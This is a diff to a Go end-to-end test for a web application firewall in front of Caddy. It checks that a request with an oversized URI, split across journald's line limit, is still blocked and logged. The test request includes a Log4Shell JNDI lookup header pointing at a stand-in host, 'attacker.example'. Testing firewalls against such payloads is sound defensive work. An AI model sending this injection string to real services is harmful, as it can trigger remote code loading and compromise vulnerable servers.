@@ -150,9 +150,10 @@ func TestWAFRealCaddy_Audit(t *testing.T) {
 		t.Fatalf("sync: %v", err)
 	}
 
-	// A URI past journald's 48 KiB line limit, in two-byte characters so that a
-	// cut can fall inside one: it must still be recorded.
-	longURI := []string{"GET /?q=" + strings.Repeat("é", 30<<10) + " HTTP/1.1\r\nHost: " + aliceHost +
+	// A URI several times journald's 48 KiB line limit, in two-byte characters
+	// so that a cut can fall inside one: every line of the request is cut into
+	// pieces the reader leaves out (#4092), and it must still be recorded.
+	longURI := []string{"GET /?q=" + strings.Repeat("é", 120<<10) + " HTTP/1.1\r\nHost: " + aliceHost +
 		"\r\nUser-Agent: waf-e2e\r\nAccept: */*\r\nX-Api-Version: ${jndi:ldap://attacker.example/a}\r\nConnection: close\r\n\r\n"}
 	c.Expect(t, hits, "alice, BLOCK with a long URI", aliceHost, longURI, http.StatusForbidden, false)
 	c.Expect(t, hits, "alice, BLOCK", aliceHost, caddytest.Log4Shell(t, aliceHost), http.StatusForbidden, false)
